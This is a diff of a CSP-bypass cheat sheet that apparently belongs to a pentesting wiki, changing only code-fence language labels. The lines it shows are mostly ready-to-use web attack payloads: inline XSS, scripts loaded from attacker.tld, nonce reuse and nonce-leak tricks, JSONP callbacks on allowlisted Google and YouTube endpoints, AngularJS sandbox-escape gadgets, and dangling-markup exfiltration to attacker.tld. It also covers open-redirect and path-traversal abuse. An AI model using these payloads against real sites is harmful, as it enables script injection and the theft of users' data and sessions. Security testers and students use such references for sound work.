@@ -40,7 +40,7 @@ Content Security Policy restricts browser resource loading and certain script be
 <summary>Recon &amp; Policy Analysis</summary>
 
 {% code title="Also check the &lt;meta http-equiv=&quot;Content-Security-Policy&quot;&gt; tag in HTML, which can carry a separate policy." overflow="wrap" %}
-```text
+```bash
 curl -sI https://target.tld/ | grep -i 'content-security-policy'
 ```
 {% endcode %}
@@ -70,31 +70,31 @@ default-src 'self'  (no script-src, no object-src, no base-uri)
 <summary>Weak Keywords: unsafe-inline / unsafe-eval / wildcards</summary>
 
 {% code title="Policy: script-src &#x27;self&#x27; &#x27;unsafe-inline&#x27;" overflow="wrap" %}
-```text
+```html
 <script>alert(document.domain)</script>
 ```
 {% endcode %}
 
 {% code title="Works whenever inline scripts are allowed (no nonce-only enforcement)." overflow="wrap" %}
-```text
+```html
 <img src=x onerror=alert(document.domain)>
 ```
 {% endcode %}
 
 {% code title="Policy: script-src &#x27;nonce-...&#x27; &#x27;unsafe-eval&#x27; — eval gadgets bypass the nonce requirement." overflow="wrap" %}
-```text
+```html
 <script>eval(location.hash.slice(1))</script>  →  #alert(document.domain)
 ```
 {% endcode %}
 
 {% code title="Policy: script-src https: loads any HTTPS origin; script-src * loads anything." overflow="wrap" %}
-```text
+```html
 <script src=https://attacker.tld/x.js></script>
 ```
 {% endcode %}
 
 {% code title="Policy: script-src &#x27;self&#x27; data:" overflow="wrap" %}
-```text
+```html
 <script src=data:text/javascript,alert(document.domain)></script>
 ```
 {% endcode %}
@@ -106,25 +106,25 @@ default-src 'self'  (no script-src, no object-src, no base-uri)
 <summary>Nonce &amp; Hash Weaknesses</summary>
 
 {% code title="Test by requesting the page twice and comparing the nonce attribute." overflow="wrap" %}
-```text
+```html
 <script nonce="REUSED_NONCE">alert(document.domain)</script>
 ```
 {% endcode %}
 
 {% code title="Reflected/stored XSS where the page&#x27;s current nonce is visible in the markup." overflow="wrap" %}
-```text
+```html
 <script src="//attacker.tld/x.js" nonce="VALID_NONCE"></script>
 ```
 {% endcode %}
 
 {% code title="Combine with dangling-markup or CSS exfiltration to read the nonce char-by-char." overflow="wrap" %}
-```text
+```html
 <link rel=preload href=//attacker.tld nonce=VALID_NONCE> / nonce-leak via <script nonce=...> attribute exfil
 ```
 {% endcode %}
 
 {% code title="Hash-based CSP only protects exact content — a CDN gadget with a matching hash still runs." overflow="wrap" %}
-```text
+```html
 <script src="https://allowed-cdn.tld/known-lib.js?VALID_NONCE_OR_HASH"></script>
 ```
 {% endcode %}
@@ -136,25 +136,25 @@ default-src 'self'  (no script-src, no object-src, no base-uri)
 <summary>Allowlisted-Host Gadgets: JSONP &amp; CDN Frameworks</summary>
 
 {% code title="Works when *.google.com (or similar) is allowlisted. JSONPBypass / Google&#x27;s list documents many such endpoints." overflow="wrap" %}
-```text
+```html
 <script src="https://accounts.google.com/o/oauth2/revoke?callback=alert(document.domain)"></script>
 ```
 {% endcode %}
 
 {% code title="Enumerate JSONP endpoints on each allowlisted domain (?callback=, ?jsonp=, ?cb=)." overflow="wrap" %}
-```text
+```html
 <script src="https://www.youtube.com/oembed?callback=alert(1)&url=https://youtu.be/x"></script>
 ```
 {% endcode %}
 
 {% code title="Allowlisted host serves AngularJS (e.g. ajax.googleapis.com, cdnjs). ng-csp avoids unsafe-eval need." overflow="wrap" %}
-```text
+```html
 <div ng-app ng-csp><div ng-click=$event.view.alert(1337)>click</div></div>  +  <script src="//ALLOWED_CDN/angular.min.js"></script>
 ```
 {% endcode %}
 
 {% code title="AngularJS &lt; 1.6 had a removable sandbox; even later versions are exploitable as CSP gadgets." overflow="wrap" %}
-```text
+```html
 <input autofocus ng-focus="$event.path|orderBy:'[].constructor.from([1],alert)'">  (AngularJS sandbox-escape style)
 ```
 {% endcode %}
@@ -166,7 +166,7 @@ default-src 'self'  (no script-src, no object-src, no base-uri)
 {% endcode %}
 
 {% code title="Reference: Lekies/Kotowicz &#x27;Trusted Types &amp; script gadgets&#x27; research and the CSP bypass cheatsheets." overflow="wrap" %}
-```text
+```html
 <script src=//ALLOWED_CDN/prototype.js></script> <script src=//ALLOWED_CDN/angular.js></script> (script-gadget chaining)
 ```
 {% endcode %}
@@ -184,13 +184,13 @@ default-src 'self'  (no script-src, no object-src, no base-uri)
 {% endcode %}
 
 {% code title="Useful when CSP blocks script execution but img/connect to your host (or a wildcard) is allowed." overflow="wrap" %}
-```text
+```html
 <img src='https://attacker.tld/log?leak=  (unclosed quote — dangling markup)
 ```
 {% endcode %}
 
 {% code title="Pick a sink whose destination scheme/host is permitted by the policy (or unconstrained)." overflow="wrap" %}
-```text
+```html
 <link rel=prefetch href="https://attacker.tld/?"  (or <meta http-equiv=refresh ...) dangling sink
 ```
 {% endcode %}
@@ -202,13 +202,13 @@ Content-Security-Policy: script-src 'self'  →  upload/host JS at https://targe
 {% endcode %}
 
 {% code title="Open redirects can also relax allowlisted-path restrictions to the host root." overflow="wrap" %}
-```text
+```html
 <script src="https://target.tld/redirect?url=https://attacker.tld/x.js"></script>
 ```
 {% endcode %}
 
 {% code title="CSP path matching is prefix-based; redirects and traversal can reach unintended files." overflow="wrap" %}
-```text
+```html
 <script src="https://allowed-cdn.tld/some/../../path/x.js">  /  ;%2f path tricks
 ```
 {% endcode %}
